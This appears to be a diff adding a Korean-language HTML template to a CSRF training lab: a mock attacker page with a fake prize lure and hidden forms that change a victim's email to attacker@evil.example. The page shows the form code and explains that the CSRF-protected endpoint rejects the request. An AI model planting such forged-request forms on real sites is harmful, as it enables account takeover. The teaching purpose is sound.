@@ -1,0 +1,21 @@
+{% extends "base.html" %}
+{% block title %}공격자 사이트{% endblock %}
+{% block content %}
+<p><a href="{{ url_for('vulnerable_email') }}">실습으로 돌아가기</a> <span class="badge vulnerable">공격자 사이트 흉내</span></p>
+<h1>축하합니다! 경품에 당첨되셨습니다</h1>
+<p>실제 공격에서는 '경품 받기' 버튼 하나만 보입니다. 여기서는 결과를 비교할 수 있게 두 개로 나눴습니다.</p>
+<form method="post" action="{{ url_for('vulnerable_email') }}">
+  <input type="hidden" name="email" value="attacker@evil.example">
+  <button>경품 받기 (취약한 사이트 공격)</button>
+</form>
+<form method="post" action="{{ url_for('safe_email') }}">
+  <input type="hidden" name="email" value="attacker@evil.example">
+  <button>경품 받기 (안전한 사이트 공격)</button>
+</form>
+<h2>버튼 뒤에 숨은 코드</h2>
+<pre>&lt;form method="post" action="/vulnerable/email"&gt;
+  &lt;input type="hidden" name="email" value="attacker@evil.example"&gt;
+  &lt;button&gt;경품 받기&lt;/button&gt;
+&lt;/form&gt;</pre>
+<p>두 번째 버튼을 누르면 '400 Bad Request'가 나옵니다. 공격자가 CSRF 토큰을 알 수 없어서 서버가 거부한 것입니다.</p>
+{% endblock %}
